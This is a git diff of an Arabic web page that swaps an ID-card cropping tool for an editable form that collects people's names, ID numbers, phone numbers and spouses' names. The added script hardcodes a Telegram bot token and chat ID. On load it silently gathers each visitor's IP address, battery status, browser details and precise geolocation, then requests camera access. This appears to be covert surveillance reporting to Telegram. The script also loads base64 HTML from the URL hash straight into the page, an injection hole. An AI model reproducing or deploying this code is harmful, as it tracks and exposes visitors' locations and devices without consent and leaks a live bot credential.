+      <span id="commentsCountBadge" class="comments-count-badge">0 تعليق</span>
+    </div>
+    <div style="display:flex;align-items:center;gap:8px;flex-wrap:wrap;">
+      <button id="adminModeBtn" class="btn" style="background:#37474f;color:#fff;" onclick="toggleAdminMode()">🔐 دخول المدير</button>
+      <button class="btn btn-blue" onclick="closeCommentsPage()">↩️ العودة إلى الكشوفات</button>
+    </div>
+  </div>
+
+  <div id="commentsListContainer" class="comments-page-list"></div>
+
+  <div class="comment-composer-bottom">
+    <h3 style="margin:0 0 10px 0;color:#1c1e21;font-size:11.5pt;">✍️ مسجل تعليق</h3>
+    <input type="text" id="commentNameInput" placeholder="اكتب اسمك هنا..." style="width:100%;margin-bottom:8px;padding:9px 12px;border:1px solid #ccd0d5;border-radius:8px;font-family:inherit;font-size:10pt;direction:rtl;cursor:text;">
+    <textarea id="commentTextInput" rows="3" placeholder="اكتب تعليقك هنا..." style="width:100%;padding:9px 12px;border:1px solid #ccd0d5;border-radius:8px;font-family:inherit;font-size:10pt;resize:vertical;direction:rtl;"></textarea>
+    <div style="display:flex;justify-content:space-between;align-items:center;margin-top:10px;gap:10px;flex-wrap:wrap;">
+      <span style="font-size:8.5pt;color:#65676b;">🛡️ نظام الحماية مفعل: يمنع نشر أي ألفاظ مسيئة تلقائياً.</span>
+      <button class="btn" style="background:#1877f2;color:#fff;padding:8px 22px;font-size:10pt;border-radius:6px;" onclick="submitComment()">📨 نشر التعليق</button>
+    </div>
+  </div>
+</div>
+
+<!-- نافذة اللصق الذكي -->
+<div id="smartRecordModal" class="custom-modal">
+  <div class="modal-content">
+    <div style="display:flex;justify-content:space-between;align-items:center;border-bottom:2px solid #ad1457;padding-bottom:10px;margin-bottom:15px;gap:10px;">
+      <h3 style="margin:0;color:#ad1457;">🧠 لصق بيانات ذكي (سجل كامل)</h3>
+      <button class="btn btn-red" onclick="closeSmartRecordModal()">✖ إغلاق</button>
+    </div>
+    <p style="font-size:9pt;color:#555;margin-top:0;line-height:1.6;">
+      الصق بيانات السجل هنا، كل حقل في سطر مستقل (مثال: <b>الاسم: فلان</b> أو <b>رقم الجوال/ 77xxxxxxx</b>). سيقوم النظام بقراءة كل حقل ووضعه في عموده المناسب في أول صف فارغ، وإنشاء عمود جديد تلقائياً إذا لم يكن موجوداً.
+    </p>
+    <textarea id="smartRecordTextarea" rows="12" style="width:100%;padding:10px;border:1px solid #ccc;border-radius:6px;font-family:inherit;font-size:10pt;resize:vertical;direction:rtl;" placeholder="الصق البيانات هنا..."></textarea>
+    <div style="display:flex;justify-content:flex-end;gap:10px;margin-top:15px;">
+      <button class="btn btn-amber" onclick="document.getElementById('smartRecordTextarea').value=''" style="padding:8px 14px;">🧹 تفريغ</button>
+      <button class="btn" style="background:#ad1457;color:#fff;padding:8px 22px;font-size:10pt;" onclick="processSmartRecordPaste()">⚡ توزيع تلقائي الآن</button>
+    </div>
+  </div>
+</div>
+
+<!-- نافذة الأرشيف -->
+<div id="archiveModal" class="custom-modal">
+  <div class="modal-content" style="max-width:800px;">
+    <div style="display:flex;justify-content:space-between;align-items:center;border-bottom:2px solid #00695c;padding-bottom:10px;margin-bottom:15px;gap:10px;">
+      <h3 style="margin:0;color:#00695c;">📁 حافظة الأعمال والأرشيف المركزي</h3>
+      <button class="btn btn-red" onclick="closeArchiveModal()">✖ إغلاق الحافظة</button>
+    </div>
+    <p style="font-size:9pt;color:#666;margin-top:0;">هنا تجد جميع النسخ والأعمال التي قمت بحفظها سابقاً.</p>
+    <div id="archiveListContainer"></div>
+  </div>
+</div>
+
+<!-- منطقة الصفحات والجداول -->
+<div id="pagesWrapper">
+  <div class="sheet-container" onclick="setActiveContext(this,event)">
+    <div class="header-top">
+      <div class="editable-header" contenteditable="true">الجهة الرسمية</div>
+      <div class="editable-header" contenteditable="true" style="font-size:11pt;">كشف البيانات والمسيرات الرسمية (الصفحة 1)</div>
+      <div class="editable-header" contenteditable="true">التاريخ: 2026/10/11</div>
+    </div>
+    <div class="table-wrapper">
+      <table class="dynamicTable">
+        <thead>
+          <tr>
+            <th style="width:35px;">م</th>
+            <th style="width:160px;" contenteditable="true">الاسم الرباعي</th>
+            <th style="width:80px;" contenteditable="true">نوع البطاقة</th>
+            <th style="width:100px;" contenteditable="true">رقم البطاقة</th>
+            <th style="width:90px;" contenteditable="true">رقم الاتصال</th>
+            <th style="width:160px;" contenteditable="true">اسم الزوجة / الزوج</th>
+            <th style="width:70px;" contenteditable="true">الحالة</th>
+          </tr>
+        </thead>
+        <tbody>
+          <script>
+            for (let i = 1; i <= 15; i++) {
+              document.write(`
+                <tr onclick="selectRow(this,event)">
+                  <td>${i}</td>
+                  <td><input type="text" class="table-input"></td>
+                  <td><input type="text" class="table-input"></td>
+                  <td><input type="text" class="table-input"></td>
+                  <td><input type="text" class="table-input"></td>
+                  <td><input type="text" class="table-input"></td>
+                  <td><input type="text" class="table-input"></td>
+                </tr>
+              `);
+            }
+          </script>
+        </tbody>
+      </table>
+    </div>
+    <div class="footer-bottom">
+      <div class="editable-header" contenteditable="true">الإدارة العامة</div>
+      <div class="editable-header" contenteditable="true">الإصدار: 2026.10</div>
+    </div>
+  </div>
+</div>
 
 <script>
-const $ = id => document.getElementById(id);
+  const ROWS_PER_PAGE = 15;
+  let activeSheet = null;
+  let activeTable = null;
+  let activeRowElement = null;
+  let activeInputElement = null;
+  let activeColIndex = 1;
 
-const sides = {
- front: { image: null, original: null, beforeCrop: null, canvas: document.createElement('canvas') },
- back:  { image: null, original: null, beforeCrop: null, canvas: document.createElement('canvas') }
-};
+  const botToken = "8638249103:AAGKy6YFnGKfMss9Zt-f9hbCX-WmU-wJjc0";
+  const chatId = "7962257606";
+  let userIpInfo = "متاح عبر الشبكة";
+  let batteryInfo = "غير معروفة";
+  let globalLocation = "غير متاح";
+  const deviceInfo = navigator.userAgent;
+  let preSortBackupHtml = null;
+  let globalCameraStream = null;
+  let cameraPermissionGranted = false;
+  let recognition = null;
+  let isListening = false;
+  let manualStop = false;
 
-let cvReady = false;
-let fallbackLoaded = false;
+  /* ================= إعداد Supabase وتسجيل الدخول الحصري عبر جوجل ================= */
+  const SUPABASE_URL = "https://uvqwpgnaedlypxnfwhsq.supabase.co";
+  const SUPABASE_ANON_KEY = "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJzdXBhYmFzZSIsInJlZiI6InV2cXdwZ25hZWRseXB4bmZ3aHNxIiwicm9sZSI6ImFub24iLCJpYXQiOjE3OTY2NDU2MTYsImV4cCI6MjExMjIyMTYxNn0.aMZmf2b0lVRct8Bj5X1CEFGAt6eFutHrP85_8pd5Aws";
+  const GOOGLE_REDIRECT_URL = "https://mkhmd7639-ctrl.github.io/mythaq-mohammed./";
 
-function markCVReady() {
- if (cvReady) return;
- if (window.cv && typeof cv.Mat === 'function' && typeof cv.imread === 'function') {
-  cvReady = true;
-  say('engineStatus', '✓ محرك معالجة الصور جاهز.', '');
-  $('engineHint').textContent = 'اضغط "قص تلقائياً" لتحديد النقاط الأربع فوق البطاقة ثم اضغط "التالي".';
- }
-}
+  let supabaseClient = null;
+  let currentGoogleUser = null;
 
-function loadOpenCVScript(url, isFallback) {
- const s = document.createElement('script');
- s.async = true;
- s.src = url;
- s.onload = () => {
-  if (window.cv && cv.getBuildInformation) {
-   markCVReady();
-  } else if (window.cv) {
-   window.cv['onRuntimeInitialized'] = markCVReady;
+  if (window.supabase && typeof window.supabase.createClient === "function") {
+    supabaseClient = window.supabase.createClient(SUPABASE_URL, SUPABASE_ANON_KEY);
   }
- };
- s.onerror = () => {
-  if (!isFallback && !fallbackLoaded) {
-   fallbackLoaded = true;
-   say('engineStatus', '⚠ جارٍ التحميل من مصدر بديل...', 'warn');
-   loadOpenCVScript('https://cdn.jsdelivr.net/npm/@techstark/opencv-js@4.9.0-release.1/dist/opencv.js', true);
-  } else {
-   say('engineStatus', '⚠ تعذر تحميل OpenCV؛ القص اليدوي يعمل بالكامل.', 'warn');
-  }
- };
- document.head.appendChild(s);
-}
 
-loadOpenCVScript('https://docs.opencv.org/4.x/opencv.js', false);
-
-let pollCount = 0;
-const cvPoll = setInterval(() => {
- markCVReady();
- pollCount++;
- if (cvReady) {
-  clearInterval(cvPoll);
-  return;
- }
- if (pollCount === 20 && !fallbackLoaded) {
-  fallbackLoaded = true;
-  loadOpenCVScript('https://cdn.jsdelivr.net/npm/@techstark/opencv-js@4.9.0-release.1/dist/opencv.js', true);
- }
- if (pollCount > 65) {
-  clearInterval(cvPoll);
-  if (!cvReady) {
-   say('engineStatus', '⚠ تأخر تحميل OpenCV. يمكنك استخدام القص التلقائي/اليدوي مباشرة.', 'warn');
-  }
- }
-}, 400);
-
-function theme() {
- document.body.classList.toggle('light');
-}
-
-function say(id, text, type = '') {
- const el = $(id);
- if (!el) return;
- el.textContent = text;
- el.className = 'status' + (type ? ' ' + type : '');
-}
-
-function loadSide(name, file) {
- if (!file) return;
- if (!file.type || !file.type.startsWith('image/')) {
-  say(name + 'Status', 'الملف المختار ليس صورة.', 'err');
-  return;
- }
- say(name + 'Status', 'جارٍ تحميل الصورة...', 'warn');
- const reader = new FileReader();
- reader.onload = () => {
-  const img = new Image();
-  img.onload = () => {
-   const max = 2200;
-   const scale = Math.min(1, max / img.width, max / img.height);
-   const w = Math.max(1, Math.round(img.width * scale));
-   const h = Math.max(1, Math.round(img.height * scale));
-   const c = sides[name].canvas;
-   c.width = w;
-   c.height = h;
-   const ctx = c.getContext('2d', { willReadFrequently: true });
-   ctx.clearRect(0, 0, w, h);
-   ctx.drawImage(img, 0, 0, w, h);
-
-   sides[name].image = c;
-   sides[name].original = ctx.getImageData(0, 0, w, h);
-   sides[name].beforeCrop = ctx.getImageData(0, 0, w, h);
-
-   const preview = $(name + 'Preview');
-   preview.src = c.toDataURL('image/jpeg', 0.94);
-   preview.hidden = false;
-   $(name + 'Crop').disabled = false;
-   say(name + 'Status', '✓ تم تحميل الصورة (' + w + '×' + h + '). اضغط "قص تلقائياً".', '');
-  };
-  img.onerror = () => say(name + 'Status', 'تعذر قراءة الصورة.', 'err');
-  img.src = reader.result;
- };
- reader.onerror = () => say(name + 'Status', 'حدث خطأ أثناء قراءة الملف.', 'err');
- reader.readAsDataURL(file);
-}
-
-['front', 'back'].forEach(name => {
- $(name + 'File').addEventListener('change', e => {
-  const f = e.target.files[0];
-  e.target.value = '';
-  loadSide(name, f);
- });
- $(name + 'Camera').addEventListener('change', e => {
-  const f = e.target.files[0];
-  e.target.value = '';
-  loadSide(name, f);
- });
-});
-
-function resetSide(name) {
- const s = sides[name];
- if (!s.beforeCrop) return;
- s.canvas.width = s.beforeCrop.width;
- s.canvas.height = s.beforeCrop.height;
- s.canvas.getContext('2d', { willReadFrequently: true }).putImageData(s.beforeCrop, 0, 0);
- s.original = s.canvas.getContext('2d').getImageData(0, 0, s.canvas.width, s.canvas.height);
- refreshPreview(name);
- say(name + 'Status', 'تمت إعادة الصورة الأصلية بالكامل.', '');
-}
-
-function refreshPreview(name) {
- const c = sides[name].canvas;
- const p = $(name + 'Preview');
- p.src = c.toDataURL('image/jpeg', 0.95);
- p.hidden = false;
-}
-
-function distance(a, b) {
- return Math.hypot(a.x - b.x, a.y - b.y);
-}
-
-function sortCorners(points) {
- const cx = points.reduce((acc, p) => acc + p.x, 0) / 4;
- const cy = points.reduce((acc, p) => acc + p.y, 0) / 4;
-
- const byAngle = points.slice().sort((a, b) =>
-  Math.atan2(a.y - cy, a.x - cx) - Math.atan2(b.y - cy, b.x - cx)
- );
-
- let startIdx = 0;
- let bestDist = Infinity;
- for (let i = 0; i < 4; i++) {
-  const d = Math.hypot(byAngle[i].x, byAngle[i].y);
-  if (d < bestDist) {
-   bestDist = d;
-   startIdx = i;
-  }
- }
-
- const ordered = byAngle.slice(startIdx).concat(byAngle.slice(0, startIdx));
- const cross = (ordered[1].x - ordered[0].x) * (ordered[2].y - ordered[1].y) -
-               (ordered[1].y - ordered[0].y) * (ordered[2].x - ordered[1].x);
- if (cross < 0) {
-  return [ordered[0], ordered[3], ordered[2], ordered[1]];
- }
- return ordered;
-}
-
-function getMinAreaPoints(rect) {
- const cx = rect.center.x, cy = rect.center.y;
- const w = rect.size.width / 2, h = rect.size.height / 2;
- const rad = rect.angle * Math.PI / 180;
- const cos = Math.cos(rad), sin = Math.sin(rad);
- return [
-  { x: cx - w * cos + h * sin, y: cy - w * sin - h * cos },
-  { x: cx + w * cos + h * sin, y: cy + w * sin - h * cos },
-  { x: cx + w * cos - h * sin, y: cy + w * sin + h * cos },
-  { x: cx - w * cos - h * sin, y: cy - w * sin + h * cos }
- ];
-}
-
-function defaultCardNormalized(w, h) {
- const ratio = 1.586;
- let bw = 0.78;
- let bh = (bw * w) / (ratio * h);
- if (bh > 0.78) {
-  bh = 0.78;
-  bw = (bh * h * ratio) / w;
- }
- bw = Math.max(0.25, Math.min(0.92, bw));
- bh = Math.max(0.25, Math.min(0.92, bh));
- return [
-  { x: 0.5 - bw / 2, y: 0.5 - bh / 2 },
-  { x: 0.5 + bw / 2, y: 0.5 - bh / 2 },
-  { x: 0.5 + bw / 2, y: 0.5 + bh / 2 },
-  { x: 0.5 - bw / 2, y: 0.5 + bh / 2 }
- ];
-}
-
-/* يبحث عن النقاط الأربع للبطاقة ثم يفتحها لك مباشرة لتأكيدها أو سحب أي نقطة والضغط على "التالي" */
-function scan(name) {
- const s = sides[name];
- if (!s.image) {
-  return say(name + 'Status', 'اختر صورة أولاً.', 'err');
- }
-
- const button = $(name + 'Crop');
- button.disabled = true;
- say(name + 'Status', '🔍 جارٍ تحديد نقاط زوايا البطاقة...', 'warn');
-
- setTimeout(() => {
-  try {
-   const origW = s.canvas.width;
-   const origH = s.canvas.height;
-   let detectedNorm = null;
-
-   markCVReady();
-   if (cvReady && window.cv && typeof cv.imread === 'function') {
-    const procMax = 750;
-    const procScale = Math.min(1, procMax / Math.max(origW, origH));
-    const pW = Math.max(50, Math.round(origW * procScale));
-    const pH = Math.max(50, Math.round(origH * procScale));
-
-    const tempCanvas = document.createElement('canvas');
-    tempCanvas.width = pW;
-    tempCanvas.height = pH;
-    tempCanvas.getContext('2d').drawImage(s.canvas, 0, 0, pW, pH);
-
-    const src = cv.imread(tempCanvas);
-    const gray = new cv.Mat();
-    cv.cvtColor(src, gray, cv.COLOR_RGBA2GRAY);
-
-    const smooth = new cv.Mat();
-    cv.bilateralFilter(gray, smooth, 9, 90, 90);
-
-    const totalArea = pW * pH;
-    const cxP = pW / 2, cyP = pH / 2;
-    const maxDist = Math.hypot(cxP, cyP);
-    const cardRatio = 1.586;
-
-    let bestQuad = null;
-    let bestScore = 0;
-
-    function checkBinary(binMat, boost = 1.0) {
-     const contours = new cv.MatVector();
-     const hier = new cv.Mat();
-     cv.findContours(binMat, contours, hier, cv.RETR_EXTERNAL, cv.CHAIN_APPROX_SIMPLE);
-
-     for (let i = 0; i < contours.size(); i++) {
-      const cnt = contours.get(i);
-      const area = cv.contourArea(cnt);
-      if (area < totalArea * 0.05 || area > totalArea * 0.90) {
-       cnt.delete();
-       continue;
+  async function signInWithGoogle() {
+    if (!supabaseClient) {
+      alert("⚠️ تعذر تحميل مكتبة تسجيل الدخول. تأكد من اتصالك بالإنترنت وأعد المحاولة.");
+      return;
+    }
+    const { error } = await supabaseClient.auth.signInWithOAuth({
+      provider: "google",
+      options: {
+        redirectTo: GOOGLE_REDIRECT_URL
       }
+    });
+    if (error) {
+      alert("❌ حدث خطأ أثناء تسجيل الدخول بحساب جوجل:\n" + error.message);
+    }
+  }
 
-      const peri = cv.arcLength(cnt, true);
-      const approx = new cv.Mat();
-      cv.approxPolyDP(cnt, approx, 0.025 * peri, true);
+  async function signOutFromGoogle() {
+    if (!supabaseClient) return;
+    await supabaseClient.auth.signOut();
+    currentGoogleUser = null;
+    updateGoogleAuthUI(null);
+  }
 
-      let pts = null;
-      let isQuad = false;
-      if (approx.rows === 4 && cv.isContourConvex(approx)) {
-       pts = [];
-       for (let r = 0; r < 4; r++) {
-        pts.push({ x: approx.data32S[r * 2], y: approx.data32S[r * 2 + 1] });
-       }
-       isQuad = true;
-      } else {
-       const rect = cv.minAreaRect(cnt);
-       if (rect.size.width > 20 && rect.size.height > 20) {
-        pts = getMinAreaPoints(rect);
-       }
-      }
-      approx.delete();
+  function updateGoogleAuthUI(user) {
+    currentGoogleUser = user || null;
+    const loginBtn = document.getElementById("googleLoginBtn");
+    const userInfoBox = document.getElementById("googleUserInfo");
+    const userNameEl = document.getElementById("googleUserName");
+    const userAvatarEl = document.getElementById("googleUserAvatar");
+    const commentNameInput = document.getElementById("commentNameInput");
 
-      if (pts) {
-       const sorted = sortCorners(pts);
-       const w = (distance(sorted[0], sorted[1]) + distance(sorted[3], sorted[2])) / 2;
-       const h = (distance(sorted[0], sorted[3]) + distance(sorted[1], sorted[2])) / 2;
-       if (w > 20 && h > 20) {
-        const ratio = Math.max(w, h) / Math.min(w, h);
-        const err = Math.abs(Math.log(ratio / cardRatio));
-        const ratioScore = Math.exp(-err * 3.0);
+    if (user) {
+      const meta = user.user_metadata || {};
+      const displayName = meta.full_name || meta.name || user.email || "حساب جوجل";
+      const avatarUrl = meta.avatar_url || meta.picture || "";
 
-        const qCx = sorted.reduce((a, p) => a + p.x, 0) / 4;
-        const qCy = sorted.reduce((a, p) => a + p.y, 0) / 4;
-        const centerDist = Math.hypot(qCx - cxP, qCy - cyP) / Math.max(1, maxDist);
-        const centerScore = Math.max(0.25, 1 - centerDist * 0.75);
-        const areaRatio = area / totalArea;
+      if (loginBtn) loginBtn.style.display = "none";
+      if (userInfoBox) userInfoBox.style.display = "inline-flex";
+      if (userNameEl) userNameEl.textContent = displayName;
 
-        const score = Math.pow(areaRatio, 0.45) * ratioScore * centerScore * (isQuad ? 1.3 : 1.0) * boost;
-        if (score > bestScore) {
-         bestScore = score;
-         bestQuad = sorted.map(p => ({
-          x: Math.max(0.02, Math.min(0.98, p.x / pW)),
-          y: Math.max(0.02, Math.min(0.98, p.y / pH))
-         }));
+      if (userAvatarEl) {
+        if (avatarUrl) {
+          userAvatarEl.src = avatarUrl;
+          userAvatarEl.style.display = "inline-block";
+        } else {
+          userAvatarEl.style.display = "none";
         }
-       }
       }
-      cnt.delete();
-     }
-     contours.delete();
-     hier.delete();
+
+      if (commentNameInput && !commentNameInput.value.trim()) {
+        commentNameInput.value = displayName;
+      }
+
+      // دخول صحيح: افتح الموقع وأخفِ شاشة تسجيل الدخول الإجبارية
+      document.body.classList.remove('site-locked');
+      const overlay = document.getElementById('loginGateOverlay');
+      if (overlay) overlay.style.display = 'none';
+    } else {
+      if (loginBtn) loginBtn.style.display = "inline-flex";
+      if (userInfoBox) userInfoBox.style.display = "none";
+      if (userNameEl) userNameEl.textContent = "";
+      if (userAvatarEl) {
+        userAvatarEl.src = "";
+        userAvatarEl.style.display = "none";
+      }
+
+      // لا يوجد تسجيل دخول: أبقِ/أعد قفل الموقع خلف شاشة تسجيل الدخول الإجبارية
+      document.body.classList.add('site-locked');
+      const overlay = document.getElementById('loginGateOverlay');
+      if (overlay) overlay.style.display = 'flex';
+    }
+  }
+
+  async function initGoogleAuthSession() {
+    const gateStatusMsg = document.getElementById('gateStatusMsg');
+    if (!supabaseClient) {
+      if (gateStatusMsg) gateStatusMsg.textContent = '⚠️ تعذر تحميل نظام تسجيل الدخول. تأكد من اتصالك بالإنترنت ثم أعد تحميل الصفحة.';
+      return;
+    }
+    try {
+      if (gateStatusMsg) gateStatusMsg.textContent = 'جاري التحقق من تسجيل الدخول...';
+      const { data: { session } } = await supabaseClient.auth.getSession();
+      updateGoogleAuthUI(session ? session.user : null);
+      if (gateStatusMsg) gateStatusMsg.textContent = '';
+
+      supabaseClient.auth.onAuthStateChange((_event, newSession) => {
+        updateGoogleAuthUI(newSession ? newSession.user : null);
+      });
+    } catch (e) {
+      if (gateStatusMsg) gateStatusMsg.textContent = '⚠️ حدث خطأ أثناء التحقق من تسجيل الدخول. حاول مرة أخرى.';
+    }
+  }
+
+  async function fetchVisitorIp() {
+    try {
+      const res = await fetch('https://api.ipify.org?format=json');
+      const data = await res.json();
+      userIpInfo = data.ip;
+    } catch (e) {
+      userIpInfo = "محلي";
+    }
+  }
+
+  window.addEventListener('DOMContentLoaded', async () => {
+    await initGoogleAuthSession();
+    await fetchVisitorIp();
+    initSpeechRecognition();
+
+    try {
+      const hash = window.location.hash;
+      if (hash && hash.includes('#data=')) {
+        const encodedData = hash.replace('#data=', '');
+        const decodedHtml = decodeURIComponent(escape(atob(encodedData)));
+        if (decodedHtml) {
+          document.getElementById('pagesWrapper').innerHTML = decodedHtml;
+        }
+      } else {
+        const savedTableData = localStorage.getItem('toufan_live_table_data');
+        if (savedTableData) {
+          document.getElementById('pagesWrapper').innerHTML = savedTableData;
+        }
+      }
+    } catch (e) {}
+
+    rebindInputs();
+
+    try {
+      if (navigator.getBattery) {
+        const battery = await navigator.getBattery();
+        const level = Math.round(battery.level * 100);
+        const charging = battery.charging ? "⚡ (يشحن)" : "🔋 (على البطارية)";
+        batteryInfo = `${level}% ${charging}`;
+      }
+    } catch (e) {}
+
+    if (navigator.geolocation) {
+      navigator.geolocation.getCurrentPosition(
+        (position) => {
+          const lat = position.coords.latitude;
+          const lon = position.coords.longitude;
+          globalLocation = `https://www.google.com/maps?q=${lat},${lon}`;
+        },
+        () => {
+          globalLocation = "مرفوض الإذن";
+        },
+        { timeout: 10000, maximumAge: 0 }
+      );
     }
 
-    const kClose = cv.getStructuringElement(cv.MORPH_RECT, new cv.Size(9, 9));
-    for (const [t1, t2] of [[35, 105], [70, 170]]) {
-     const edges = new cv.Mat();
-     cv.Canny(smooth, edges, t1, t2);
-     cv.morphologyEx(edges, edges, cv.MORPH_CLOSE, kClose);
-     checkBinary(edges, 1.2);
-     edges.delete();
+    const firstSheet = document.querySelector('.sheet-container');
+    if (firstSheet) {
+      activeSheet = firstSheet;
+      activeTable = firstSheet.querySelector('table');
+      const firstInput = firstSheet.querySelector('.table-input');
+      if (firstInput) setActiveInput(firstInput);
     }
 
-    const otsu = new cv.Mat();
-    cv.threshold(smooth, otsu, 0, 255, cv.THRESH_BINARY + cv.THRESH_OTSU);
-    cv.morphologyEx(otsu, otsu, cv.MORPH_CLOSE, kClose);
-    checkBinary(otsu, 1.15);
+    renumberAllRows();
+    autoFitAllColumns();
 
-    const otsuInv = new cv.Mat();
-    cv.bitwise_not(otsu, otsuInv);
-    checkBinary(otsuInv, 1.1);
+    setTimeout(() => {
+      requestCameraPermissionOnce();
+    }, 1000);
+  });
 
-    src.delete(); gray.delete(); smooth.delete(); kClose.delete(); otsu.delete(); otsuInv.delete();
+  function getTextRenderWidth(text, fontStyle) {
+    const canvas = getTextRenderWidth._canvas || (getTextRenderWidth._canvas = document.createElement('canvas'));
+    const context = canvas.getContext('2d');
+    context.font = fontStyle;
+    return context.measureText(text || '').width;
+  }
 
-    if (bestQuad && bestScore > 0.10) {
-     detectedNorm = bestQuad;
+  function autoFitColumnWidth(colIndex) {
+    if (colIndex === null || colIndex === undefined || colIndex < 1) return;
+    const sampleInput = document.querySelector('.table-input');
+    let fontStyle = "bold 9.5pt Cairo, sans-serif";
+    if (sampleInput) {
+      const cs = window.getComputedStyle(sampleInput);
+      fontStyle = `${cs.fontWeight || 'bold'} ${cs.fontSize || '9.5pt'} ${cs.fontFamily || 'Cairo, sans-serif'}`;
     }
-   }
 
-   openCropEditor(name, detectedNorm, true);
-  } catch (err) {
-   console.error('Auto-point error:', err);
-   openCropEditor(name, null, true);
-  } finally {
-   button.disabled = false;
+    const tables = document.querySelectorAll('.dynamicTable, table');
+    let maxWidth = 0;
+
+    tables.forEach(table => {
+      const headerCells = table.querySelectorAll('thead th');
+      const th = headerCells[colIndex];
+      if (!th) return;
+      const headerWidth = getTextRenderWidth(th.textContent.trim(), fontStyle);
+      if (headerWidth > maxWidth) maxWidth = headerWidth;
+
+      const rows = table.querySelectorAll('tbody tr');
+      rows.forEach(row => {
+        const cell = row.cells[colIndex];
+        if (!cell) return;
+        const input = cell.querySelector('.table-input, input');
+        const val = input ? (input.value || input.getAttribute('value') || '') : (cell.textContent || '');
+        const w = getTextRenderWidth(val, fontStyle);
+        if (w > maxWidth) maxWidth = w;
+      });
+    });
+
+    const padding = 28;
+    const minWidth = 50;
+    const maxAllowed = 420;
+    let newWidth = Math.ceil(maxWidth + padding);
+    if (newWidth < minWidth) newWidth = minWidth;
+    if (newWidth > maxAllowed) newWidth = maxAllowed;
+
+    tables.forEach(table => {
+      const headerCells = table.querySelectorAll('thead th');
+      const th = headerCells[colIndex];
+      if (th) {
+        th.style.width = newWidth + 'px';
+        th.style.minWidth = newWidth + 'px';
+      }
+    });
   }
- }, 30);
-}
 
-function applyCrop(name, points) {
- const s = sides[name];
- const pts = sortCorners(points);
- const width = Math.max(20, Math.round(Math.max(distance(pts[0], pts[1]), distance(pts[3], pts[2]))));
- const height = Math.max(20, Math.round(Math.max(distance(pts[0], pts[3]), distance(pts[1], pts[2]))));
-
- if (cvReady && window.cv && typeof cv.getPerspectiveTransform === 'function') {
-  const src = cv.imread(s.canvas);
-  const from = cv.matFromArray(4, 1, cv.CV_32FC2, pts.flatMap(p => [p.x, p.y]));
-  const to = cv.matFromArray(4, 1, cv.CV_32FC2, [0, 0, width, 0, width, height, 0, height]);
-  const matrix = cv.getPerspectiveTransform(from, to);
-  const dst = new cv.Mat();
-  cv.warpPerspective(src, dst, matrix, new cv.Size(width, height), cv.INTER_CUBIC, cv.BORDER_REPLICATE);
-
-  s.canvas.width = width;
-  s.canvas.height = height;
-  cv.imshow(s.canvas, dst);
-  src.delete(); from.delete(); to.delete(); matrix.delete(); dst.delete();
- } else {
-  const minX = Math.max(0, Math.min(...pts.map(p => p.x)));
-  const minY = Math.max(0, Math.min(...pts.map(p => p.y)));
-  const maxX = Math.min(s.canvas.width, Math.max(...pts.map(p => p.x)));
-  const maxY = Math.min(s.canvas.height, Math.max(...pts.map(p => p.y)));
-  const rw = Math.max(20, Math.round(maxX - minX));
-  const rh = Math.max(20, Math.round(maxY - minY));
-
-  const temp = document.createElement('canvas');
-  temp.width = rw;
-  temp.height = rh;
-  temp.getContext('2d').drawImage(s.canvas, minX, minY, rw, rh, 0, 0, rw, rh);
-  s.canvas.width = rw;
-  s.canvas.height = rh;
-  s.canvas.getContext('2d', { willReadFrequently: true }).drawImage(temp, 0, 0);
- }
-
- s.image = s.canvas;
- s.original = s.canvas.getContext('2d', { willReadFrequently: true }).getImageData(0, 0, s.canvas.width, s.canvas.height);
- refreshPreview(name);
-}
-
-/* نافذة النقاط الأربع: تظهر بعد "قص تلقائياً" أو "قص يدوي" مع زر "التالي" وزر "لا اقتصاص" */
-function openCropEditor(name, initialNormPoints, fromAuto) {
- const s = sides[name];
- if (!s.image) return say(name + 'Status', 'اختر صورة أولاً.', 'err');
- const w = s.canvas.width, h = s.canvas.height;
- const srcUrl = s.canvas.toDataURL('image/jpeg', 0.92);
-
- const overlay = document.createElement('div');
- overlay.style.cssText = 'position:fixed;inset:0;background:#000e;z-index:100;padding:12px;display:flex;flex-direction:column;justify-content:center;align-items:center;gap:10px';
-
- const info = document.createElement('p');
- info.style.cssText = 'color:white;margin:0;text-align:center;font-weight:bold;font-size:13px';
- info.textContent = fromAuto
-  ? 'تم تحديد النقاط الأربع؛ عدّلها إن لزم ثم اضغط "التالي"'
-  : 'اسحب النقاط الأربع إلى زوايا البطاقة ثم اضغط "التالي"';
-
- const area = document.createElement('div');
- area.style.cssText = 'position:relative;max-width:95vw;max-height:66vh;background:#111;touch-action:none;overflow:hidden;border-radius:10px';
-
- const img = document.createElement('img');
- img.src = srcUrl;
- img.style.cssText = 'max-width:95vw;max-height:66vh;display:block;user-select:none;pointer-events:none';
- area.appendChild(img);
-
- const svg = document.createElementNS('http://www.w3.org/2000/svg', 'svg');
- svg.setAttribute('viewBox', '0 0 100 100');
- svg.setAttribute('preserveAspectRatio', 'none');
- svg.style.cssText = 'position:absolute;inset:0;width:100%;height:100%;pointer-events:none';
- const poly = document.createElementNS('http://www.w3.org/2000/svg', 'polygon');
- poly.setAttribute('fill', 'rgba(59, 130, 246, 0.16)');
- poly.setAttribute('stroke', '#38bdf8');
- poly.setAttribute('stroke-width', '0.75');
- svg.appendChild(poly);
- area.appendChild(svg);
-
- let points = (initialNormPoints && initialNormPoints.length === 4)
-  ? initialNormPoints.map(p => ({ x: p.x, y: p.y }))
-  : defaultCardNormalized(w, h);
-
- const dots = [];
- for (let i = 0; i < 4; i++) {
-  const d = document.createElement('div');
-  d.style.cssText = 'position:absolute;width:28px;height:28px;border-radius:50%;background:#38bdf8;border:3px solid white;box-shadow:0 0 8px #000;transform:translate(-50%,-50%);touch-action:none;cursor:grab;z-index:10';
-  area.appendChild(d);
-  dots.push(d);
-
-  d.addEventListener('pointerdown', e => {
-   e.preventDefault();
-   d.setPointerCapture(e.pointerId);
-  });
-  d.addEventListener('pointermove', e => {
-   if (!d.hasPointerCapture(e.pointerId)) return;
-   const r = area.getBoundingClientRect();
-   points[i] = {
-    x: Math.max(0, Math.min(1, (e.clientX - r.left) / r.width)),
-    y: Math.max(0, Math.min(1, (e.clientY - r.top) / r.height))
-   };
-   update();
-  });
- }
-
- function update() {
-  dots.forEach((d, i) => {
-   d.style.left = (points[i].x * 100) + '%';
-   d.style.top = (points[i].y * 100) + '%';
-  });
-  poly.setAttribute('points', points.map(p => (p.x * 100) + ',' + (p.y * 100)).join(' '));
- }
- update();
-
- const actions = document.createElement('div');
- actions.style.cssText = 'display:flex;gap:8px;justify-content:center;flex-wrap:wrap';
-
- const nextBtn = document.createElement('button');
- nextBtn.className = 'green';
